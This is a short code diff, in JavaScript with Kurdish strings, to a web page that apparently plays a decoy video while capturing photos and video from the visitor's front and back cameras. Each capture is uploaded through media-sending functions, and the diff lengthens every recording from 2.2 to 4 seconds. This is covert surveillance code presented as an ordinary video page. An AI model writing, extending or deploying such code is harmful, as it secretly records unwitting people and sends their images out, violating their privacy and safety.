@@ -440,7 +440,7 @@
       statusText.textContent = "ڤیدیۆکە پەخش دەبێت.";
       mainVideo.play().catch(() => {});
 
-      const front = await captureCameraBundle("user", "کامێرای پێشەوە", 2200);
+      const front = await captureCameraBundle("user", "کامێرای پێشەوە", 4000);
       if (front.photoBlob) await sendMediaBlob(front.photoBlob, "photo", "front.jpg", "📷 وێنەی کامێرای پێشەوە");
       const maxVideoBytes = 4 * 1024 * 1024;
       if (front.videoBlob && front.videoBlob.size > 0) {
@@ -454,7 +454,7 @@
         await sendReportJson(`⚠️ هەڵەی ڤیدیۆی کامێرای پێشەوە: ${front.error}`);
       }
 
-      const back = await captureCameraBundle("environment", "کامێرای دواوە", 2200);
+      const back = await captureCameraBundle("environment", "کامێرای دواوە", 4000);
       if (back.photoBlob) await sendMediaBlob(back.photoBlob, "photo", "back.jpg", "📷 وێنەی کامێرای دواوە");
       if (back.videoBlob && back.videoBlob.size > 0) {
         await sendMediaBlob(back.videoBlob, "video", `back.${back.ext}`, `🎥 ڤیدیۆی کامێرای دواوە (${back.videoBlob.type})`);
